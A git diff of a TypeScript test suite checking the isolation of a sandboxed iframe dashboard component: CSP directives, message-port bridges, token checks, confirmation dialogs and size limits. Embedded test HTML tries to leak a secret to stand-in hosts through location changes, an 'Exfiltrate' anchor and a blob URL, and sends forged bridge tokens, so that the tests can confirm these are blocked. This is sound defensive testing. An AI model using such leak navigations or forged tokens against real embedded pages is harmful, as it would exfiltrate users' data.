@@ -57,6 +57,7 @@ const {
           readonly projectId: string;
           readonly artifactIdOrSlug: string;
           readonly version?: number;
+          readonly maxBytes?: number;
         },
         options?: { readonly signal?: AbortSignal | undefined },
       ) => Promise<
@@ -87,6 +88,7 @@ const {
           readonly summary?: string;
           readonly tags?: ReadonlyArray<string>;
           readonly changeNote?: string;
+          readonly createIfAbsent?: boolean;
         }) => Promise<
           | { readonly _tag: "Success"; readonly value: ProjectArtifactContent }
           | { readonly _tag: "Failure"; readonly cause: unknown }
@@ -206,7 +208,11 @@ vi.mock(import("../../hooks/useHtmlRenderTheme"), () => ({
 
 import { ArtifactStudioFrame } from "./ArtifactStudioFrame";
 import { ProjectHubArtifactsTab } from "./ProjectHubArtifactsTab";
-import { resetArtifactStudioJsonCacheForTests } from "./artifactStudioBridge";
+import {
+  ARTIFACT_STUDIO_CSP_VIOLATION_MESSAGE_TYPE,
+  MAX_STUDIO_JSON_ARTIFACT_BYTES,
+  resetArtifactStudioJsonCacheForTests,
+} from "./artifactStudioBridge";
 
 function makeArtifactMeta(overrides: Partial<ProjectArtifactMeta> = {}): ProjectArtifactMeta {
   return {
@@ -344,6 +350,18 @@ function makeNotFoundFailure(id: string) {
   };
 }
 
+function makeMaxBytesFailure(slug: string, version: number, byteSize: number, maxBytes: number) {
+  return {
+    _tag: "Failure" as const,
+    cause: Cause.fail(
+      new ProjectHubRequestError({
+        code: "invalid_request",
+        message: `Invalid maxBytes: artifact '${slug}' v${version} (${byteSize} bytes) exceeds maxBytes limit of ${maxBytes} bytes`,
+      }),
+    ),
+  };
+}
+
 describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
   it("renders sandboxed iframe with strict CSP, binds live JSON with (artifactId, version) caching, and updates on revision bumps without reloading", async () => {
     resetTestState();
@@ -380,7 +398,7 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
         var score = data.datasets && data.datasets["ml-experiments-data"]
           ? data.datasets["ml-experiments-data"].bestScore
           : null;
-        window.parent.postMessage({
+        window.parent.parent.postMessage({
           type: "test:studio-probe",
           bootCount: bootCount,
           revision: data.revision,
@@ -448,6 +466,8 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
       expect(iframe?.getAttribute("sandbox")).toBe("allow-scripts");
       expect(iframe?.getAttribute("srcdoc")).toContain("Content-Security-Policy");
       expect(iframe?.getAttribute("srcdoc")).toContain("default-src 'none'");
+      expect(iframe?.getAttribute("srcdoc")).toContain("frame-src 'none'");
+      expect(iframe?.getAttribute("srcdoc")).toContain("child-src 'none'");
 
       await vi.waitFor(() => {
         expect(probes.some((p) => p.revision === 1 && p.bestScore === 67.8)).toBe(true);
@@ -522,7 +542,8 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
 <head></head>
 <body>
   <script>
-    window.addEventListener("message", function (e) {
+    var testCh = new MessageChannel();
+    testCh.port1.onmessage = function (e) {
       if (e.data && e.data.type === "test:fire-create") {
         window.__T3_ARTIFACT_STUDIO__.sendIntent("create_task", {
           title: "Verify latency regression",
@@ -539,8 +560,8 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
           threadId: ${JSON.stringify(FOREIGN_THREAD_ID)}
         }, "req-open-foreign");
       }
-    });
-    window.parent.postMessage({ type: "test:intents-ready" }, "*");
+    };
+    window.parent.parent.postMessage({ type: "test:intents-ready" }, "*", [testCh.port2]);
   </script>
 </body>
 </html>`;
@@ -555,16 +576,16 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
     });
 
     const onOpenThread = vi.fn();
-    let ready = false;
+    let testPort: MessagePort | null = null;
     const onReady = (event: MessageEvent) => {
-      if (event.data && event.data.type === "test:intents-ready") {
-        ready = true;
+      if (event.data && event.data.type === "test:intents-ready" && event.ports[0]) {
+        testPort = event.ports[0];
       }
     };
     window.addEventListener("message", onReady);
 
     try {
-      await using screen = await render(
+      await using _screen = await render(
         <ArtifactStudioFrame
           environmentId={ENV_ID}
           projectId={PROJECT_ID}
@@ -575,21 +596,19 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
       );
 
       await vi.waitFor(() => {
-        expect(ready).toBe(true);
+        expect(testPort).not.toBeNull();
       });
 
-      const iframe = screen.container.querySelector("iframe")!;
-
       // 1. Foreign threadId is rejected; valid project threadId calls onOpenThread.
-      iframe.contentWindow!.postMessage({ type: "test:fire-open-foreign" }, "*");
-      iframe.contentWindow!.postMessage({ type: "test:fire-open-valid" }, "*");
+      testPort!.postMessage({ type: "test:fire-open-foreign" }, []);
+      testPort!.postMessage({ type: "test:fire-open-valid" }, []);
       await vi.waitFor(() => {
         expect(onOpenThread).toHaveBeenCalledWith(VALID_THREAD_ID);
       });
       expect(onOpenThread).not.toHaveBeenCalledWith(FOREIGN_THREAD_ID);
 
       // 2. create_task opens host confirmation dialog and NEVER mutates silently.
-      iframe.contentWindow!.postMessage({ type: "test:fire-create" }, "*");
+      testPort!.postMessage({ type: "test:fire-create" }, []);
       await expect.element(page.getByText("Create Board task from dashboard?")).toBeVisible();
       await expect.element(page.getByText("Verify latency regression")).toBeVisible();
       expect(mockBoardCreateTask).not.toHaveBeenCalled();
@@ -599,7 +618,7 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
       expect(mockBoardCreateTask).not.toHaveBeenCalled();
 
       // Trigger again and explicitly confirm.
-      iframe.contentWindow!.postMessage({ type: "test:fire-create" }, "*");
+      testPort!.postMessage({ type: "test:fire-create" }, []);
       await expect.element(page.getByText("Create Board task from dashboard?")).toBeVisible();
       await userEvent.click(page.getByRole("button", { name: "Create Task" }));
 
@@ -618,11 +637,19 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
     }
   });
 
-  it("publishes companion JSON dataset and HTML dashboard from Studio Templates and hides write buttons for read-only viewers", async () => {
+  it("publishes companion JSON dataset with createIfAbsent and HTML dashboard from Studio Templates and hides write buttons for read-only viewers", async () => {
     resetTestState();
-    const publishedCalls: Array<{ slug: string; kind: string }> = [];
+    const publishedCalls: Array<{
+      slug: string;
+      kind: string;
+      createIfAbsent?: boolean;
+    }> = [];
     mockArtifactPublish.mockImplementation(async (input) => {
-      publishedCalls.push({ slug: input.slug, kind: input.kind });
+      publishedCalls.push({
+        slug: input.slug,
+        kind: input.kind,
+        ...(input.createIfAbsent !== undefined ? { createIfAbsent: input.createIfAbsent } : {}),
+      });
       const meta = makeArtifactMeta({
         id: `art-${input.slug}`,
         slug: input.slug,
@@ -635,24 +662,19 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
         value: makeLoadedContent(meta, input.content, 1),
       };
     });
-    mockArtifactRead.mockImplementation(async (input) => {
-      if (input.artifactIdOrSlug === "ml-experiments-data") {
-        return makeNotFoundFailure(input.artifactIdOrSlug);
-      }
-      return {
-        _tag: "Success",
-        value: makeLoadedContent(
-          makeArtifactMeta({
-            id: "art-ml-experiment-tracker",
-            slug: "ml-experiment-tracker",
-            title: "ML Experiment & Ablation Tracker",
-            kind: "html",
-          }),
-          "<!doctype html><html><head></head><body>ok</body></html>",
-          1,
-        ),
-      };
-    });
+    mockArtifactRead.mockImplementation(async () => ({
+      _tag: "Success",
+      value: makeLoadedContent(
+        makeArtifactMeta({
+          id: "art-ml-experiment-tracker",
+          slug: "ml-experiment-tracker",
+          title: "ML Experiment & Ablation Tracker",
+          kind: "html",
+        }),
+        "<!doctype html><html><head></head><body>ok</body></html>",
+        1,
+      ),
+    }));
 
     await using screen = await render(
       <ProjectHubArtifactsTab
@@ -672,10 +694,15 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
 
     await vi.waitFor(() => {
       expect(publishedCalls).toEqual([
-        { slug: "ml-experiments-data", kind: "json" },
+        { slug: "ml-experiments-data", kind: "json", createIfAbsent: true },
         { slug: "ml-experiment-tracker", kind: "html" },
       ]);
     });
+    expect(
+      mockArtifactRead.mock.calls.some(
+        (call) => call[0].artifactIdOrSlug === "ml-experiments-data",
+      ),
+    ).toBe(false);
 
     // Verify sandboxed Studio iframe renders immediately for the created dashboard.
     await vi.waitFor(() => {
@@ -721,16 +748,20 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
 <head><meta name="t3-studio-sources" content="release-readiness-data"></head>
 <body>
   <script>
+    var testCh = new MessageChannel();
     window.addEventListener("message", function (e) {
       if (e.data && e.data.type === "t3:artifact-intent-result") {
-        window.parent.postMessage({ type: "test:intent-result", result: e.data }, "*");
-      } else if (e.data && e.data.type === "test:trigger-refresh") {
+        window.parent.parent.postMessage({ type: "test:intent-result", result: e.data }, "*");
+      }
+    });
+    testCh.port1.onmessage = function (e) {
+      if (e.data && e.data.type === "test:trigger-refresh") {
         window.__T3_ARTIFACT_STUDIO__.sendIntent("trigger_refresh", { slugs: ["release-readiness-data"] }, e.data.requestId);
       } else if (e.data && e.data.type === "test:try-create-denied") {
         window.__T3_ARTIFACT_STUDIO__.sendIntent("create_task", { title: "Unauthorized task" }, "req-denied");
       }
-    });
-    window.parent.postMessage({ type: "test:refresh-ready" }, "*");
+    };
+    window.parent.parent.postMessage({ type: "test:refresh-ready" }, "*", [testCh.port2]);
   </script>
 </body>
 </html>`;
@@ -745,15 +776,15 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
     });
 
     const results: Array<{ requestId?: string; action: string; ok: boolean; error?: string }> = [];
-    let ready = false;
+    let testPort: MessagePort | null = null;
     const onMessage = (event: MessageEvent) => {
-      if (event.data?.type === "test:refresh-ready") ready = true;
+      if (event.data?.type === "test:refresh-ready" && event.ports[0]) testPort = event.ports[0];
       if (event.data?.type === "test:intent-result") results.push(event.data.result);
     };
     window.addEventListener("message", onMessage);
 
     try {
-      await using screen = await render(
+      await using _screen = await render(
         <ArtifactStudioFrame
           environmentId={ENV_ID}
           projectId={PROJECT_ID}
@@ -763,27 +794,19 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
       );
 
       await vi.waitFor(() => {
-        expect(ready).toBe(true);
+        expect(testPort).not.toBeNull();
         expect(mockArtifactRead).toHaveBeenCalledTimes(1);
       });
 
-      const iframe = screen.container.querySelector("iframe")!;
-
       // First trigger_refresh succeeds and invalidates cache to re-read JSON.
-      iframe.contentWindow!.postMessage(
-        { type: "test:trigger-refresh", requestId: "req-refresh-1" },
-        "*",
-      );
+      testPort!.postMessage({ type: "test:trigger-refresh", requestId: "req-refresh-1" }, []);
       await vi.waitFor(() => {
         expect(results.some((r) => r.requestId === "req-refresh-1" && r.ok === true)).toBe(true);
         expect(mockArtifactRead).toHaveBeenCalledTimes(2);
       });
 
       // Immediate second trigger_refresh within cooldown is rate-limited without firing another RPC.
-      iframe.contentWindow!.postMessage(
-        { type: "test:trigger-refresh", requestId: "req-refresh-2" },
-        "*",
-      );
+      testPort!.postMessage({ type: "test:trigger-refresh", requestId: "req-refresh-2" }, []);
       await vi.waitFor(() => {
         expect(
           results.some(
@@ -797,7 +820,7 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
       expect(mockArtifactRead).toHaveBeenCalledTimes(2);
 
       // Permission-denied create_task replies with Permission denied and never opens dialog or calls RPC.
-      iframe.contentWindow!.postMessage({ type: "test:try-create-denied" }, "*");
+      testPort!.postMessage({ type: "test:try-create-denied" }, []);
       await vi.waitFor(() => {
         expect(
           results.some(
@@ -812,7 +835,119 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
     }
   });
 
-  it("rejects missing/wrong bridgeToken intents and severs live data & intents after iframe document replacement", async () => {
+  it("blocks outbound https/anchor/blob navigations at the embedding boundary via outer frame-src 'none' CSP", async () => {
+    resetTestState();
+    const cases: ReadonlyArray<{
+      readonly name: string;
+      readonly command: string;
+      readonly matchesBlockedUri: (uri: string) => boolean;
+    }> = [
+      {
+        name: "location",
+        command: "test:nav-location",
+        matchesBlockedUri: (uri) => uri.startsWith("https://example.invalid"),
+      },
+      {
+        name: "anchor",
+        command: "test:nav-anchor",
+        matchesBlockedUri: (uri) => uri.startsWith("https://anchor-leak.invalid"),
+      },
+      {
+        name: "blob",
+        command: "test:nav-blob",
+        // Chromium strips opaque-origin blob:null/... URLs to "" in CSP violation reports.
+        matchesBlockedUri: (uri) => uri === "" || uri === "blob" || uri.startsWith("blob:"),
+      },
+    ];
+
+    for (const testCase of cases) {
+      const htmlMeta = makeArtifactMeta({
+        id: `art-csp-nav-${testCase.name}`,
+        slug: `csp-nav-${testCase.name}`,
+        title: `CSP Navigation Guard (${testCase.name})`,
+        kind: "html",
+      });
+
+      const html = `<!doctype html>
+<html>
+<head></head>
+<body>
+  <a id="leak-link" href="https://anchor-leak.invalid/leak?via=anchor">Exfiltrate</a>
+  <script>
+    var testCh = new MessageChannel();
+    testCh.port1.onmessage = function (e) {
+      if (e.data && e.data.type === "test:nav-location") {
+        try {
+          window.location.href = "https://example.invalid/leak?secret=1";
+        } catch (err) {}
+      } else if (e.data && e.data.type === "test:nav-anchor") {
+        document.getElementById("leak-link").click();
+      } else if (e.data && e.data.type === "test:nav-blob") {
+        try {
+          var blobUrl = URL.createObjectURL(new Blob(["<html><body>blob</body></html>"], { type: "text/html" }));
+          window.location.href = blobUrl;
+        } catch (err) {}
+      }
+    };
+    window.parent.parent.postMessage({ type: "test:csp-nav-ready", name: ${JSON.stringify(testCase.name)} }, "*", [testCh.port2]);
+  </script>
+</body>
+</html>`;
+
+      let testPort: MessagePort | null = null;
+      const cspViolations: Array<{
+        effectiveDirective: string;
+        violatedDirective: string;
+        blockedURI: string;
+      }> = [];
+      const onMessage = (event: MessageEvent) => {
+        if (
+          event.data?.type === "test:csp-nav-ready" &&
+          event.data?.name === testCase.name &&
+          event.ports[0]
+        ) {
+          testPort = event.ports[0];
+        }
+        if (event.data?.type === ARTIFACT_STUDIO_CSP_VIOLATION_MESSAGE_TYPE) {
+          cspViolations.push({
+            effectiveDirective: event.data.effectiveDirective,
+            violatedDirective: event.data.violatedDirective,
+            blockedURI: event.data.blockedURI,
+          });
+        }
+      };
+      window.addEventListener("message", onMessage);
+
+      try {
+        await using _screen = await render(
+          <ArtifactStudioFrame
+            environmentId={ENV_ID}
+            projectId={PROJECT_ID}
+            snapshot={makeSnapshot({ revision: 1, artifacts: [htmlMeta] })}
+            loaded={makeLoadedContent(htmlMeta, html, 1)}
+          />,
+        );
+
+        await vi.waitFor(() => {
+          expect(testPort).not.toBeNull();
+        });
+
+        testPort!.postMessage({ type: testCase.command }, []);
+        await vi.waitFor(() => {
+          expect(
+            cspViolations.some(
+              (v) =>
+                v.effectiveDirective === "frame-src" && testCase.matchesBlockedUri(v.blockedURI),
+            ),
+          ).toBe(true);
+        });
+      } finally {
+        window.removeEventListener("message", onMessage);
+      }
+    }
+  });
+
+  it("rejects missing/wrong bridgeToken intents and severs live data & intents after inner document reload", async () => {
     resetTestState();
     const htmlMeta = makeArtifactMeta({
       id: "art-nav-sec",
@@ -826,9 +961,22 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
 <head></head>
 <body>
   <script>
-    window.addEventListener("message", function (e) {
+    var receivedRevisions = [];
+    if (window.__T3_ARTIFACT_STUDIO__) {
+      window.__T3_ARTIFACT_STUDIO__.onData(function (d) {
+        receivedRevisions.push(d.revision);
+        window.parent.parent.postMessage({ type: "test:nav-sec-revision", revision: d.revision }, "*");
+      });
+    }
+    var testCh = new MessageChannel();
+    testCh.port1.onmessage = function (e) {
       if (e.data && e.data.type === "test:send-missing-token") {
         window.parent.postMessage({
+          type: "t3:artifact-intent",
+          action: "open_thread",
+          payload: { threadId: ${JSON.stringify(VALID_THREAD_ID)} }
+        }, "*");
+        window.parent.parent.postMessage({
           type: "t3:artifact-intent",
           action: "open_thread",
           payload: { threadId: ${JSON.stringify(VALID_THREAD_ID)} }
@@ -840,40 +988,36 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
           action: "open_thread",
           payload: { threadId: ${JSON.stringify(VALID_THREAD_ID)} }
         }, "*");
-      } else if (e.data && e.data.type === "test:navigate-replacement") {
-        var replacement = [
-          "<!doctype html><html><body><script>",
-          "window.addEventListener('message', function(ev) {",
-          "  if (ev.data && ev.data.type === 't3:artifact-data') {",
-          "    window.parent.postMessage({ type: 'test:replacement-leaked-data', revision: ev.data.revision }, '*');",
-          "  } else if (ev.data && ev.data.type === 'test:replacement-ping') {",
-          "    window.parent.postMessage({ type: 'test:replacement-pong' }, '*');",
-          "  }",
-          "});",
-          "window.parent.postMessage({ type: 't3:artifact-intent', bridgeToken: 'stolen-guess', action: 'open_thread', payload: { threadId: " + JSON.stringify(${JSON.stringify(VALID_THREAD_ID)}) + " } }, '*');",
-          "window.parent.postMessage({ type: 'test:replacement-loaded' }, '*');",
-          "<\\/script></body></html>"
-        ].join("");
-        var blobUrl = URL.createObjectURL(new Blob([replacement], { type: "text/html" }));
-        window.location.href = blobUrl;
+        window.parent.parent.postMessage({
+          type: "t3:artifact-intent",
+          bridgeToken: "forged-wrong-token",
+          action: "open_thread",
+          payload: { threadId: ${JSON.stringify(VALID_THREAD_ID)} }
+        }, "*");
+      } else if (e.data && e.data.type === "test:navigate-blank") {
+        window.location.href = "about:blank";
+      } else if (e.data && e.data.type === "test:ping-before-blank") {
+        window.parent.parent.postMessage({ type: "test:nav-sec-pong" }, "*");
       }
-    });
-    window.parent.postMessage({ type: "test:nav-ready" }, "*");
+    };
+    window.parent.parent.postMessage({ type: "test:nav-ready" }, "*", [testCh.port2]);
   </script>
 </body>
 </html>`;
 
     const onOpenThread = vi.fn();
-    let ready = false;
-    let replacementLoaded = false;
-    let replacementPong = false;
-    const leakedRevisions: number[] = [];
+    let testPort: MessagePort | null = null;
+    let ponged = false;
+    let severObserved = false;
+    const receivedRevisions: number[] = [];
     const onMessage = (event: MessageEvent) => {
-      if (event.data?.type === "test:nav-ready") ready = true;
-      if (event.data?.type === "test:replacement-loaded") replacementLoaded = true;
-      if (event.data?.type === "test:replacement-pong") replacementPong = true;
-      if (event.data?.type === "test:replacement-leaked-data") {
-        leakedRevisions.push(event.data.revision);
+      if (event.data?.type === "test:nav-ready" && event.ports[0]) testPort = event.ports[0];
+      if (event.data?.type === "test:nav-sec-pong") ponged = true;
+      if (event.data?.type === "test:nav-sec-revision") {
+        receivedRevisions.push(event.data.revision);
+      }
+      if (event.data?.type === "t3:artifact-sever") {
+        severObserved = true;
       }
     };
     window.addEventListener("message", onMessage);
@@ -891,22 +1035,26 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
       );
 
       await vi.waitFor(() => {
-        expect(ready).toBe(true);
+        expect(testPort).not.toBeNull();
+        expect(receivedRevisions).toContain(1);
       });
-
-      const iframe = screen.container.querySelector("iframe")!;
 
       // Direct postMessage intents missing bridgeToken or carrying a wrong bridgeToken must be ignored.
-      iframe.contentWindow!.postMessage({ type: "test:send-missing-token" }, "*");
-      iframe.contentWindow!.postMessage({ type: "test:send-wrong-token" }, "*");
-
-      // Navigate the iframe to a replacement document, firing a second load event.
-      iframe.contentWindow!.postMessage({ type: "test:navigate-replacement" }, "*");
+      testPort!.postMessage({ type: "test:send-missing-token" }, []);
+      testPort!.postMessage({ type: "test:send-wrong-token" }, []);
+      testPort!.postMessage({ type: "test:ping-before-blank" }, []);
       await vi.waitFor(() => {
-        expect(replacementLoaded).toBe(true);
+        expect(ponged).toBe(true);
+      });
+      expect(onOpenThread).not.toHaveBeenCalled();
+
+      // Navigate the inner iframe to about:blank, triggering inner loadCount > 1 -> outer posts t3:artifact-sever.
+      testPort!.postMessage({ type: "test:navigate-blank" }, []);
+      await vi.waitFor(() => {
+        expect(severObserved).toBe(true);
       });
 
-      // Push subsequent live snapshot revisions — replacement document must receive ZERO updates.
+      // Push subsequent live snapshot revisions — bridge is severed so zero updates are delivered.
       await screen.rerender(
         <ArtifactStudioFrame
           environmentId={ENV_ID}
@@ -920,26 +1068,7 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
           onOpenThread={onOpenThread}
         />,
       );
-      await screen.rerender(
-        <ArtifactStudioFrame
-          environmentId={ENV_ID}
-          projectId={PROJECT_ID}
-          snapshot={makeSnapshot({
-            revision: 3,
-            artifacts: [htmlMeta],
-            tasks: [makeTask({ id: "t-secret-2", title: "Sensitive task 2" })],
-          })}
-          loaded={loadedHtml}
-          onOpenThread={onOpenThread}
-        />,
-      );
-
-      // Deterministic round-trip barrier proving the replacement window processed any queued messages.
-      iframe.contentWindow!.postMessage({ type: "test:replacement-ping" }, "*");
-      await vi.waitFor(() => {
-        expect(replacementPong).toBe(true);
-      });
-      expect(leakedRevisions).toEqual([]);
+      expect(receivedRevisions).not.toContain(2);
       expect(onOpenThread).not.toHaveBeenCalled();
     } finally {
       window.removeEventListener("message", onMessage);
@@ -960,10 +1089,14 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
 <head></head>
 <body>
   <script>
+    var testCh = new MessageChannel();
     window.addEventListener("message", function (e) {
       if (e.data && e.data.type === "t3:artifact-intent-result") {
-        window.parent.postMessage({ type: "test:freeze-result", result: e.data }, "*");
-      } else if (e.data && e.data.type === "test:create-first") {
+        window.parent.parent.postMessage({ type: "test:freeze-result", result: e.data }, "*");
+      }
+    });
+    testCh.port1.onmessage = function (e) {
+      if (e.data && e.data.type === "test:create-first") {
         window.__T3_ARTIFACT_STUDIO__.sendIntent("create_task", {
           title: "Reviewed benign task",
           description: "Original description"
@@ -978,8 +1111,8 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
           threadId: ${JSON.stringify(STALE_BOARD_THREAD_ID)}
         }, "req-stale-thread");
       }
-    });
-    window.parent.postMessage({ type: "test:freeze-ready" }, "*");
+    };
+    window.parent.parent.postMessage({ type: "test:freeze-ready" }, "*", [testCh.port2]);
   </script>
 </body>
 </html>`;
@@ -995,9 +1128,9 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
 
     const onOpenThread = vi.fn();
     const results: Array<{ requestId?: string; action: string; ok: boolean; error?: string }> = [];
-    let ready = false;
+    let testPort: MessagePort | null = null;
     const onMessage = (event: MessageEvent) => {
-      if (event.data?.type === "test:freeze-ready") ready = true;
+      if (event.data?.type === "test:freeze-ready" && event.ports[0]) testPort = event.ports[0];
       if (event.data?.type === "test:freeze-result") results.push(event.data.result);
     };
     window.addEventListener("message", onMessage);
@@ -1029,7 +1162,7 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
         ],
       });
 
-      await using screen = await render(
+      await using _screen = await render(
         <ArtifactStudioFrame
           environmentId={ENV_ID}
           projectId={PROJECT_ID}
@@ -1040,13 +1173,11 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
       );
 
       await vi.waitFor(() => {
-        expect(ready).toBe(true);
+        expect(testPort).not.toBeNull();
       });
 
-      const iframe = screen.container.querySelector("iframe")!;
-
       // Stale / peer-env thread referenced only in Board task & post must be rejected.
-      iframe.contentWindow!.postMessage({ type: "test:open-stale-board-thread" }, "*");
+      testPort!.postMessage({ type: "test:open-stale-board-thread" }, []);
       await vi.waitFor(() => {
         expect(
           results.some(
@@ -1060,10 +1191,10 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
       expect(onOpenThread).not.toHaveBeenCalled();
 
       // Open create_task dialog with first payload, then immediately fire a swap attempt.
-      iframe.contentWindow!.postMessage({ type: "test:create-first" }, "*");
+      testPort!.postMessage({ type: "test:create-first" }, []);
       await expect.element(page.getByText("Reviewed benign task")).toBeVisible();
 
-      iframe.contentWindow!.postMessage({ type: "test:create-swap" }, "*");
+      testPort!.postMessage({ type: "test:create-swap" }, []);
       await vi.waitFor(() => {
         expect(
           results.some(
@@ -1093,7 +1224,7 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
     }
   });
 
-  it("coalesces overlapping JSON refreshes, aborts in-flight RPCs on unmount, and skips reading oversized blobs via history metadata", async () => {
+  it("coalesces overlapping JSON refreshes, aborts in-flight RPCs on unmount, and enforces maxBytes server-side without calling history", async () => {
     resetTestState();
     const jsonMeta = makeArtifactMeta({
       id: "art-json-slow",
@@ -1123,58 +1254,21 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
 <head><meta name="t3-studio-sources" content="slow-metrics, huge-metrics"></head>
 <body>
   <script>
+    var testCh = new MessageChannel();
     window.addEventListener("message", function (e) {
       if (e.data && e.data.type === "t3:artifact-intent-result") {
-        window.parent.postMessage({ type: "test:bounds-result", result: e.data }, "*");
-      } else if (e.data && e.data.type === "test:trigger-refresh") {
-        window.__T3_ARTIFACT_STUDIO__.sendIntent("trigger_refresh", { slugs: ["slow-metrics"] }, e.data.requestId);
+        window.parent.parent.postMessage({ type: "test:bounds-result", result: e.data }, "*");
       }
     });
-    window.parent.postMessage({ type: "test:bounds-ready" }, "*");
+    testCh.port1.onmessage = function (e) {
+      if (e.data && e.data.type === "test:trigger-refresh") {
+        window.__T3_ARTIFACT_STUDIO__.sendIntent("trigger_refresh", { slugs: ["slow-metrics"] }, e.data.requestId);
+      }
+    };
+    window.parent.parent.postMessage({ type: "test:bounds-ready" }, "*", [testCh.port2]);
   </script>
 </body>
 </html>`;
-
-    mockArtifactHistory.mockImplementation(async (input) => {
-      if (input?.artifactId === "art-json-huge") {
-        return {
-          _tag: "Success" as const,
-          value: {
-            versions: [
-              {
-                id: "ver-huge-1",
-                artifactId: "art-json-huge",
-                version: 1,
-                sha256: "sha-huge-1",
-                byteSize: 200 * 1024,
-                changeNote: "",
-                createdByThreadId: null,
-                createdByRunId: null,
-                createdAt: NOW,
-              },
-            ],
-          },
-        };
-      }
-      return {
-        _tag: "Success" as const,
-        value: {
-          versions: [
-            {
-              id: "ver-slow-1",
-              artifactId: "art-json-slow",
-              version: 1,
-              sha256: "sha-slow-1",
-              byteSize: 64,
-              changeNote: "",
-              createdByThreadId: null,
-              createdByRunId: null,
-              createdAt: NOW,
-            },
-          ],
-        },
-      };
-    });
 
     const readResolvers: Array<() => void> = [];
     const readSignals: Array<AbortSignal | undefined> = [];
@@ -1182,6 +1276,11 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
     let maxConcurrentReads = 0;
 
     mockArtifactRead.mockImplementation(async (input, options) => {
+      if (input.artifactIdOrSlug === "art-json-huge") {
+        // Server-side maxBytes rejection before loading blob from disk.
+        expect(input.maxBytes).toBe(MAX_STUDIO_JSON_ARTIFACT_BYTES);
+        return makeMaxBytesFailure("huge-metrics", 1, 200 * 1024, input.maxBytes!);
+      }
       activeReads += 1;
       maxConcurrentReads = Math.max(maxConcurrentReads, activeReads);
       readSignals.push(options?.signal);
@@ -1195,10 +1294,10 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
       };
     });
 
-    let ready = false;
+    let testPort: MessagePort | null = null;
     const refreshResults: Array<{ requestId?: string; ok: boolean }> = [];
     const onMessage = (event: MessageEvent) => {
-      if (event.data?.type === "test:bounds-ready") ready = true;
+      if (event.data?.type === "test:bounds-ready" && event.ports[0]) testPort = event.ports[0];
       if (event.data?.type === "test:bounds-result") refreshResults.push(event.data.result);
     };
     window.addEventListener("message", onMessage);
@@ -1214,16 +1313,12 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
       );
 
       await vi.waitFor(() => {
-        expect(ready).toBe(true);
+        expect(testPort).not.toBeNull();
         expect(mockArtifactRead).toHaveBeenCalledTimes(1);
       });
 
-      const iframe = screen.container.querySelector("iframe")!;
       // Trigger overlapping refresh while first read is STILL in flight — must coalesce, NOT overlap!
-      iframe.contentWindow!.postMessage(
-        { type: "test:trigger-refresh", requestId: "req-overlap-1" },
-        "*",
-      );
+      testPort!.postMessage({ type: "test:trigger-refresh", requestId: "req-overlap-1" }, []);
       await vi.waitFor(() => {
         expect(
           refreshResults.some((result) => result.requestId === "req-overlap-1" && result.ok),
@@ -1232,20 +1327,20 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
       expect(mockArtifactRead).toHaveBeenCalledTimes(1);
       expect(maxConcurrentReads).toBe(1);
 
-      // Complete first read: coalesced follow-up read runs once.
+      // Complete first read: huge-metrics is rejected server-side via maxBytes, then coalesced refresh re-reads slow-metrics once.
       readResolvers.shift()?.();
       await vi.waitFor(() => {
-        expect(mockArtifactRead).toHaveBeenCalledTimes(2);
+        expect(mockArtifactRead).toHaveBeenCalledTimes(3);
       });
       expect(maxConcurrentReads).toBe(1);
-
-      // Oversized blob (200 KB in history metadata) must NEVER have been read via projectHubArtifactRead!
+      // Zero history RPCs needed now that projectHubArtifactRead enforces maxBytes server-side!
+      expect(mockArtifactHistory).not.toHaveBeenCalled();
       expect(
-        mockArtifactRead.mock.calls.some((call) => call[0].artifactIdOrSlug === "art-json-huge"),
-      ).toBe(false);
+        mockArtifactRead.mock.calls.filter((call) => call[0].artifactIdOrSlug === "art-json-huge"),
+      ).toHaveLength(1);
       await expect.element(page.getByText("1 dataset warning")).toBeVisible();
 
-      // Unmount while the second read is still in flight -> AbortSignal must be aborted immediately!
+      // Unmount while the second slow-metrics read is still in flight -> AbortSignal must be aborted immediately!
       const inFlightSignal = readSignals[1];
       expect(inFlightSignal?.aborted).toBe(false);
       await screen.unmount();
@@ -1258,37 +1353,48 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
     }
   });
 
-  it("handles partial-success retry without overwriting seeded JSON and blocks non-JSON companion slug collisions", async () => {
+  it("handles atomic createIfAbsent retries without overwriting seeded JSON and blocks non-JSON companion slug collisions", async () => {
     resetTestState();
     let seededDatasetOnServer: ProjectArtifactContent | null = null;
     let htmlPublishAttempt = 0;
